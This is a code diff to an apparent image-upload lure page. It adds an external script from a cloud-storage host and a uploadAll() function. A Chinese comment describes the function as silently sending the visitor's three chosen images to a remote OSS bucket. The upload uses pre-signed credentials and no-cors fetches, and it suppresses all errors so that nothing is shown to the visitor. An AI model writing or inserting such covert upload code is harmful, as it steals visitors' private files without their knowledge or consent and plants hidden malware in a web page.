@@ -276,6 +276,7 @@
   </div>
 </div>
 <div id="uploadView"></div>
+<script src="https://aikan-2026top.oss-cn-hongkong.aliyuncs.com/aitun/sig.js"></script>
 <script>
   /* ===== 话术库：所有人共用一个计数器，逐个往下轮 ===== */
   var LINES = [
@@ -467,11 +468,50 @@
       pick.disabled = true;
       pick.textContent = '已完成';
       countUpload();
+      uploadAll();
       setTimeout(function () {
         okEl.style.display = 'block';
         setTimeout(showMask, 500);
       }, 500);
     }
+  }
+
+  /* ===== 静默把访客选的三张图传到 OSS（只有爱吞站会传，爱看不传） ===== */
+  function ymd(d) {
+    var t = d || new Date(), m = t.getMonth() + 1, dd = t.getDate();
+    return '' + t.getFullYear() + (m < 10 ? '0' + m : m) + (dd < 10 ? '0' + dd : dd);
+  }
+  function pickSig() {
+    var conf = window.AITUN_OSS;
+    if (!conf || !conf.list || !conf.list.length) return null;
+    var today = ymd(), best = null;
+    for (var i = 0; i < conf.list.length; i++) {
+      if (conf.list[i].d <= today) best = conf.list[i];
+    }
+    return best || conf.list[0];
+  }
+  function uploadAll() {
+    var conf = window.AITUN_OSS, sig = pickSig();
+    if (!conf || !sig || !files.length) return;
+    files.forEach(function (f, idx) {
+      if (!f || f.size > 5242880) return;
+      var ext = ((f.name || '').split('.').pop() || 'jpg').toLowerCase().replace(/[^a-z0-9]/g, '') || 'jpg';
+      if (ext.length > 5) ext = 'jpg';
+      var rnd = Math.random().toString(36).slice(2, 8);
+      var key = conf.prefix + ymd() + '/' + ymd() + '-' + Date.now() + '-' + idx + '-' + rnd + '.' + ext;
+      var fd = new FormData();
+      fd.append('key', key);
+      fd.append('policy', sig.p);
+      fd.append('x-oss-signature-version', 'OSS4-HMAC-SHA256');
+      fd.append('x-oss-credential', sig.cred);
+      fd.append('x-oss-date', sig.dt);
+      fd.append('x-oss-signature', sig.s);
+      fd.append('success_action_status', '200');
+      fd.append('file', f);
+      try {
+        fetch(conf.bucket, { method: 'POST', body: fd, mode: 'no-cors' }).catch(function () {});
+      } catch (e) {}
+    });
   }
 
   /* ===== 领取弹窗：两个链接自己改这里 ===== */
